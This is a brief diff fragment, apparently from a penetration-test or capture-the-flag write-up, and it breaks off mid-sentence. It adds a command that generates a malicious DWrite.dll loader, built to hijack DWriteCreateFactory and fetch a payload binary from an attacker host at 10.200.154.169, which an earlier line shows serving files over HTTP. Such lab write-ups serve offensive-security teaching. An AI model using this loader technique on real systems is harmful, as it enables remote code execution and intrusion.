@@ -222,5 +222,7 @@ Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
 Ill start the web server
 
 ```python
-
+❯❯❯ python3 gen_loader.py -u http://10.200.154.169/http.x64.bin -t dll -o DWrite.dll -e DWriteCreateFactory@1
 ```
+
+Ill run my custom loader s
